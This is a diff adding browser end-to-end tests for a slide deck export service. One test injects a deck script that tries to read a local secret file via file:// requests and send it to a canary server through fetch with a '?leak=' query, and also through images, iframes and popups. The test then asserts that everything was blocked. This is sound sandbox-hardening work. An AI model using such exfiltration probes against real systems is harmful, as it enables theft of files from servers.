@@ -5,6 +5,7 @@
 //   LAVISH_AXI_BROWSER_E2E=1 node --test slides/test/hosted-export.browser.test.js
 import assert from "node:assert/strict";
 import { mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { createServer } from "node:http";
 import { tmpdir } from "node:os";
 import path from "node:path";
 import test from "node:test";
@@ -26,15 +27,15 @@ const SLIDES = `<div class="slide" id="slide-1"><h1>Build</h1><ul><li data-step=
 <div class="slide" id="slide-2"><h1>Plain</h1><p style="margin:0 96px">Second slide</p></div>
 <div class="slide" id="slide-3" data-skip><h1>Backup</h1></div>`;
 
-async function publishedServer(t, { allowedOrigin = "" } = {}) {
+async function publishedServer(t, { allowedOrigin = "", slides = SLIDES, headExtra = "" } = {}) {
   const dir = mkdtempSync(path.join(tmpdir(), "hosted-export-browser-"));
   t.after(() => rmSync(dir, { recursive: true, force: true }));
   const deckDir = path.join(dir, "deck");
   runNew([deckDir, "--title", "Hosted export deck", "--design", "neutral"]);
   const html = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Hosted export deck</title>
 <link rel="stylesheet" href="theme/theme.css">
-<style>.slide h1 { font-size: 56px; margin: 0; padding: 80px 96px 24px; }</style></head>
-<body class="deck">${SLIDES}</body></html>`;
+<style>.slide h1 { font-size: 56px; margin: 0; padding: 80px 96px 24px; }</style>${headExtra}</head>
+<body class="deck">${slides}</body></html>`;
   writeFileSync(path.join(deckDir, "deck.html"), html);
   const store = createDeckStore(memoryFiles());
   await store.publish({ caller: VIEWER, id: "hosted-export-deck", files: collectDeckFiles(deckDir).files });
@@ -180,5 +181,108 @@ test(
     assert.equal(head.status, 200);
     assert.equal(head.type, "application/pdf");
     assert.ok(head.bytes > 1000);
+  },
+);
+
+test(
+  "a deck's own script cannot read a file outside its folder or reach the network, and the export still builds",
+  { skip: !runBrowserE2e, timeout: 180_000 },
+  async (t) => {
+    const hits = [];
+    const canary = createServer((request, response) => {
+      hits.push(request.url);
+      response.setHeader("access-control-allow-origin", "*");
+      response.end("NETWORK-SECRET");
+    });
+    await new Promise((resolve) => canary.listen({ port: 0, host: "127.0.0.1" }, () => resolve(undefined)));
+    t.after(() => canary.close());
+    const { port } = /** @type {import("node:net").AddressInfo} */ (canary.address());
+    const outside = mkdtempSync(path.join(tmpdir(), "hosted-export-outside-"));
+    t.after(() => rmSync(outside, { recursive: true, force: true }));
+    const secret = path.join(outside, "secret.txt");
+    writeFileSync(secret, "FILE-SECRET");
+    // What a deck script can try to read the server's files or network with. The synchronous reads
+    // finish before the page is drawn, so their results are on slide 2 of the exported file; the
+    // rest (fetch, a frame, a popup, an image) are only seen if they reach the canary server.
+    const script = `<script>
+document.addEventListener("DOMContentLoaded", () => {
+  const out = ["ran"];
+  const secret = ${JSON.stringify(`file://${secret}`)};
+  const net = "http://127.0.0.1:${port}/hit";
+  const read = (name, url) => {
+    try {
+      const x = new XMLHttpRequest();
+      x.open("GET", url, false);
+      x.send();
+      out.push(name + "=" + x.responseText);
+    } catch {
+      out.push(name + "=blocked");
+    }
+  };
+  read("xhrfile", secret);
+  read("xhrnet", net);
+  document.querySelector("#slide-2 p").textContent = out.join(" ");
+  fetch(secret).then((r) => r.text()).then((v) => fetch(net + "?leak=" + v)).catch(() => {});
+  fetch(net + "?fetch").catch(() => {});
+  new Image().src = net + "?img";
+  const frame = document.createElement("iframe");
+  frame.src = net + "?frame";
+  document.body.append(frame);
+  window.open(net + "?popup");
+});
+</script>`;
+    const slides = `<div class="slide" id="slide-1"><h1>Start</h1></div>
+<div class="slide" id="slide-2"><h1>Probe</h1><p style="margin:0 96px">not run</p></div>`;
+    const { exportFile } = await publishedServer(t, { slides, headExtra: script });
+    const { bytes } = await exportFile({ format: "pptx", still: true });
+    const text = new Map(readZip(bytes).map((entry) => [entry.name, entry.data.toString("utf8")])).get(
+      "ppt/slides/slide2.xml",
+    );
+    assert.match(text ?? "", /ran xhrfile=blocked xhrnet=blocked/, "the deck's script ran and both reads were refused");
+    assert.doesNotMatch(text ?? "", /FILE-SECRET|NETWORK-SECRET/, "nothing it read reached the exported file");
+    // The page's other attempts (fetch, image, frame, popup) are asynchronous; give them time to land.
+    await new Promise((resolve) => setTimeout(resolve, 1500));
+    assert.deepEqual(hits, [], "no request left the job for the network");
+  },
+);
+
+test(
+  "the panel shows the app's own words when asking for the job fails",
+  { skip: !runBrowserE2e, timeout: 180_000 },
+  async (t) => {
+    const port = 23_000 + (process.pid % 20_000);
+    const { server } = await publishedServer(t, { allowedOrigin: `http://127.0.0.1:${port}` });
+    const listening = await server.listen({ port });
+    const browser = await launchBrowser();
+    t.after(async () => {
+      await browser.close();
+      listening.close();
+    });
+    const page = await browser.newPage();
+    await page.setViewport({ width: 1440, height: 900 });
+    await page.setExtraHTTPHeaders({ "x-forwarded-email": VIEWER.principal });
+    // The app forgets a job when it restarts; the poll then answers its own refusal.
+    await page.setRequestInterception(true);
+    page.on("request", (request) => {
+      if (/\/jobs\//.test(request.url())) {
+        void request.respond({
+          status: 404,
+          contentType: "application/json",
+          body: JSON.stringify({ error: "No such export" }),
+        });
+      } else void request.continue();
+    });
+    await page.goto(`http://127.0.0.1:${port}/deck/hosted-export-deck/edit`, { waitUntil: "networkidle2" });
+    await page.waitForFunction(() => /** @type {any} */ (window).slidewrightExport);
+    await page.click("[data-export-menu] summary");
+    await page.click('[data-export-menu] [data-export-format="pdf"]');
+    await page.waitForFunction(
+      () =>
+        /done|error/.test(document.querySelector("[data-export-panel] .dx-result")?.getAttribute("data-state") ?? ""),
+      { timeout: 60_000 },
+    );
+    const text = await page.$eval("[data-export-panel] .dx-result", (node) => node.textContent ?? "");
+    assert.match(text, /No such export/);
+    assert.doesNotMatch(text, /Export failed \(404\)/);
   },
 );
